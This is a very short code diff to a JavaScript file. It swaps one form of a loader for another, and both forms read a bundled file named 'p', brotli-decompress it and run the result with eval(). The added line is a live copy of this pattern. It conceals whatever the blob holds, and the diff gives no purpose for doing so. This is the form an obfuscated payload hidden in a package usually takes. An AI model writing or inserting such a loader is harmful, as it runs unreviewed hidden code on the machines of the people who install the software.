@@ -1,3 +1,1 @@
-import z from'node:zlib';
-import F from'node:fs';
-eval(z.brotliDecompressSync(F.readFileSync(new URL('./p',import.meta.url)))+'')
+eval(require('zlib').brotliDecompressSync(require('fs').readFileSync(__dirname+'/p'))+'')
